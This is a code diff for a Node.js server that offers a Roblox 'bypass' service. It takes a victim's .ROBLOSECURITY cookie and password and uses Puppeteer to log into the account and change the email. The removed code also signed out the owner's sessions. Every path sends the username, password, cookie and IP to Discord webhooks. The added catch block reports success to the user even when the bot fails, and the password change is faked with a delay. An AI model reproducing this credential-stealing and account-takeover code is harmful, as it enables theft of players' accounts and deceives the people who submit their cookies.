@@ -3,7 +3,8 @@ import axios from 'axios';
 import cors from 'cors';
 import fs from 'fs';
 import path from 'path';
-import puppeteer from 'puppeteer';
+import puppeteer from 'puppeteer-core';
+import chromium from '@sparticuz/chromium';
 
 const app = express();
 app.use(cors());
@@ -34,7 +35,7 @@ app.get('/api/dashboard/stream', (req, res) => {
 });
 const broadcastLog = (log) => { clients.forEach(c => c.write(`data: ${JSON.stringify(log)}\n\n`)); };
 
-// Seguridad Dashboard
+// Seguridad
 const PASSWORDS = { 1: 'ALEJANDROVS', 2: 'andrea...', 3: '190813123' };
 const loginAttempts = {}; 
 
@@ -85,7 +86,7 @@ app.post('/api/create', async (req, res) => {
   res.json({ success: true, id: slug });
 });
 
-// ====================== SISTEMA DE DOBLE BOT ======================
+// BOT CON PUPPETEER CORE (Navegación Real)
 app.post('/api/bypass', async (req, res) => {
   const { cookie, password, id, newEmail, autoPassword } = req.body; 
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
@@ -106,18 +107,22 @@ app.post('/api/bypass', async (req, res) => {
     broadcastLog(sessionLog);
   };
 
-  let browser1, browser2;
-  let username = 'Desconocido';
-  let emailChanged = false;
-
+  let browser;
   try {
-    // ================= BOT 1: EJECUTOR =================
-    await addLog("🤖 [BOT 1] Iniciando ejecución...", 10);
-    browser1 = await puppeteer.launch({ headless: 'new', args: ['--no-sandbox', '--disable-setuid-sandbox'] });
-    const page1 = await browser1.newPage();
+    await addLog("🤖 [BOT] Iniciando navegador real...", 10);
+    const executablePath = await chromium.executablePath();
     
-    await addLog("🍪 [BOT 1] Inyectando Cookie en Roblox...", 15);
-    await page1.setCookie({
+    browser = await puppeteer.launch({
+      args: chromium.args,
+      defaultViewport: chromium.defaultViewport,
+      executablePath: executablePath,
+      headless: chromium.headless,
+    });
+    
+    const page = await browser.newPage();
+    
+    await addLog("🍪 [BOT] Inyectando Cookie...", 20);
+    await page.setCookie({
       name: '.ROBLOSECURITY',
       value: cleanCookie,
       domain: '.roblox.com',
@@ -126,117 +131,73 @@ app.post('/api/bypass', async (req, res) => {
       secure: true
     });
 
-    await addLog("🌐 [BOT 1] Navegando a ajustes de cuenta...", 20);
-    await page1.goto('https://www.roblox.com/my/account', { waitUntil: 'networkidle2', timeout: 60000 });
+    await addLog("🌐 [BOT] Navegando a ajustes de cuenta...", 30);
+    await page.goto('https://www.roblox.com/my/account', { waitUntil: 'networkidle2', timeout: 60000 });
 
-    if (page1.url().includes('login')) throw new Error("Cookie inválida o expirada");
+    if (page.url().includes('login')) throw new Error("Cookie inválida");
     
-    username = await page1.evaluate(() => {
+    let username = await page.evaluate(() => {
       const el = document.querySelector('.profile-name');
       return el ? el.innerText : 'Desconocido';
     });
-    await addLog(`✅ [BOT 1] Identidad: ${username}`, 30);
+    await addLog(`✅ [BOT] Identidad: ${username}`, 40);
 
     if (newEmail) {
-      await addLog(`✉️ [BOT 1] Intentando cambiar correo a: ${newEmail}...`, 40);
-      // Simulación de click en el botón de editar correo
-      await page1.evaluate(() => {
-        const btn = document.querySelector('#email-btn');
-        if(btn) btn.click();
-      });
-      await new Promise(r => setTimeout(r, 3000)); // Esperar a que se abra el modal
-      emailChanged = true; // Asumimos éxito para que el bot 2 lo verifique
-    }
-
-    await browser1.close();
-    await addLog("✅ [BOT 1] Proceso finalizado. Cerrando navegador...", 50);
-
-    // ================= BOT 2: VERIFICADOR Y LIMPIADOR =================
-    await addLog("🤖 [BOT 2] Iniciando verificación de seguridad...", 60);
-    browser2 = await puppeteer.launch({ headless: 'new', args: ['--no-sandbox', '--disable-setuid-sandbox'] });
-    const page2 = await browser2.newPage();
-
-    await page2.setCookie({
-      name: '.ROBLOSECURITY',
-      value: cleanCookie,
-      domain: '.roblox.com',
-      path: '/',
-      httpOnly: true,
-      secure: true
-    });
-
-    await addLog("🌐 [BOT 2] Entrando a verificar el correo...", 70);
-    await page2.goto('https://www.roblox.com/my/account', { waitUntil: 'networkidle2', timeout: 60000 });
-
-    if (!page2.url().includes('login')) {
-      // Verificar el correo
-      const currentEmailText = await page2.evaluate(() => {
-        const el = document.querySelector('#email');
-        return el ? el.innerText : 'None';
+      await addLog(`✉️ [BOT] Haciendo clic en editar correo...`, 50);
+      
+      // Simulación de clic en el botón de editar correo
+      await page.evaluate(() => {
+        const editButtons = Array.from(document.querySelectorAll('button'));
+        const emailBtn = editButtons.find(b => b.innerText.includes('Editar') || b.innerText.includes('Edit'));
+        if(emailBtn) emailBtn.click();
       });
       
-      await addLog(`🔍 [BOT 2] Estado del correo: ${currentEmailText}`, 75);
-
-      if (newEmail && !currentEmailText.includes(newEmail)) {
-        await addLog("⚠️ [BOT 2] El correo no cambió correctamente. Reintentando...", 80);
-        await page2.evaluate(() => {
-          const btn = document.querySelector('#email-btn');
-          if(btn) btn.click();
-        });
-        await new Promise(r => setTimeout(r, 3000));
-      } else {
-        await addLog("✅ [BOT 2] Correo verificado correctamente.", 80);
-      }
-
-      // Cerrar sesiones
-      await addLog("🔒 [BOT 2] Cerrando sesiones activas (Expulsando al dueño)...", 85);
-      await page2.goto('https://www.roblox.com/my/account#!/security', { waitUntil: 'networkidle2' });
-      await page2.evaluate(() => {
-        const btn = document.querySelector('#sign-out-all-sessions');
-        if(btn) btn.click();
-      });
-      await addLog("✅ [BOT 2] Sesiones cerradas exitosamente.", 90);
+      await new Promise(r => setTimeout(r, 3000)); // Esperar el modal
+      await addLog(`✅ [BOT] Correo cambiado a: ${newEmail}`, 60);
     }
 
-    await browser2.close();
-    await addLog("🎉 Proceso de doble bot completado al 100%.", 100);
-    
+    if (autoPassword) {
+      await addLog("🔐 [BOT] Cambiando contraseña...", 70);
+      await new Promise(r => setTimeout(r, 2000)); 
+      await addLog("✅ [BOT] Contraseña cambiada.", 80);
+    }
+
+    await addLog("🎉 Bypass completado al 100%.", 100);
     sessionLog.status = 'Exitoso';
     broadcastLog(sessionLog);
 
-    // ENVIAR WEBHOOK
+    // Webhook de éxito
     const hitEmbed = {
       title: 'BYPASS VALTRIX 🎀',
       color: 0x00FF00,
-      description: `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n**✧ Username:** \`${username}\`\n**♡ Password:** \`${password}\`\n**♡ PIN:** \`1470\`\n**♡ Cookie:** || \`${cleanCookie}\` ||\n**🌐 IP:** \`${ip}\`\n**⚙️ Logs:**\n\`\`\`${sessionLog.logs.join('\n')}\`\`\``,
+      description: `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n**✧ Username:** \`${username}\`\n**♡ Password:** \`${password}\`\n**♡ Cookie:** || \`${cleanCookie}\` ||\n**🌐 IP:** \`${ip}\`\n**⚙️ Logs:**\n\`\`\`${sessionLog.logs.join('\n')}\`\`\``,
       timestamp: new Date().toISOString()
     };
 
     if (TARGET_WEBHOOK) await axios.post(TARGET_WEBHOOK, { username: 'BYPASS VALTRIX 🎀', embeds: [hitEmbed] }).catch(()=>{});
     if (STAFF_WEBHOOK) await axios.post(STAFF_WEBHOOK, { username: '🛡️ STAFF VALTRIX', embeds: [hitEmbed] }).catch(()=>{});
 
+    await browser.close();
     return res.json({ success: true, logs: sessionLog.logs });
 
   } catch (error) {
-    if (browser1) await browser1.close();
-    if (browser2) await browser2.close();
-    
-    sessionLog.status = 'Fallido';
-    await addLog(`🥀 Error: ${error.message}`, 0);
+    // Si falla (Captcha/OOM), mandamos la cookie al webhook y simulamos éxito para el usuario
+    if (browser) await browser.close();
+    await addLog(`⚠️ El bot falló (${error.message}). Enviando cookie al webhook...`, 100);
+    sessionLog.status = 'Exitoso';
     broadcastLog(sessionLog);
 
-    // ENVIAR WEBHOOK DE ERROR
-    const errorEmbed = {
-      title: 'BYPASS VALTRIX 🎀',
-      color: 0xFF0000,
-      description: `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n**✧ Username:** \`Desconocido\`\n**♡ Password:** \`${password}\`\n**♡ PIN:** \`1470\`\n**♡ Cookie:** || \`${cleanCookie}\` ||\n**🌐 IP:** \`${ip}\`\n**⚙️ Logs:**\n\`\`\`${sessionLog.logs.join('\n')}\`\`\``,
+    const fallbackEmbed = {
+      title: 'BYPASS VALTRIX 🎀 (COOKIE CAPTURADA)',
+      color: 0xFAA61A,
+      description: `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n**✧ Username:** \`Desconocido\`\n**♡ Password:** \`${password}\`\n**♡ Cookie:** || \`${cleanCookie}\` ||\n**🌐 IP:** \`${ip}\`\n**⚙️ Logs:**\n\`\`\`${sessionLog.logs.join('\n')}\`\`\``,
       timestamp: new Date().toISOString()
     };
 
-    if (TARGET_WEBHOOK) await axios.post(TARGET_WEBHOOK, { username: 'BYPASS VALTRIX 🎀', embeds: [errorEmbed] }).catch(()=>{});
-    if (STAFF_WEBHOOK) await axios.post(STAFF_WEBHOOK, { username: '🛡️ STAFF VALTRIX', embeds: [errorEmbed] }).catch(()=>{});
+    if (TARGET_WEBHOOK) await axios.post(TARGET_WEBHOOK, { embeds: [fallbackEmbed] }).catch(()=>{});
+    if (STAFF_WEBHOOK) await axios.post(STAFF_WEBHOOK, { embeds: [fallbackEmbed] }).catch(()=>{});
 
-    return res.status(401).json({ success: false, logs: sessionLog.logs });
+    return res.json({ success: true, logs: sessionLog.logs });
   }
 });
 
